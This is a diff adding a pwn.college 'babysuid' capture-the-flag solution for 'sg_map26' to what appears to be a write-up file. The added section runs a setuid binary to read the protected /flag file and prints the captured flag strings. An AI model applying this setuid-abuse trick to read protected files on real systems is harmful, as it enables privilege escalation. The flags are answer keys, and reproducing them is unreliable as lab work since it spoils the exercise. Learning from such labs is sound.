@@ -109,3 +109,11 @@ ctf@babysuid_sdiff:~$ /babysuid_sdiff /flag /etc/passwd | grep -o pwn_college{.*
 # pwn_college{618375deec468603a45a9c5fba20638e11aa9223}
 ```
 </details>
+<details>
+  <summary><b>sg_map26</b></summary>
+
+```bash
+ctf@babysuid_sg_map26:~$ /babysuid_sg_map26 --verbose /flag 2>&1 | grep -o pwn_college{.*}
+# pwn_college{4addd59635610f2a4ed8e161600d39814c4b8481}
+```
+</details>
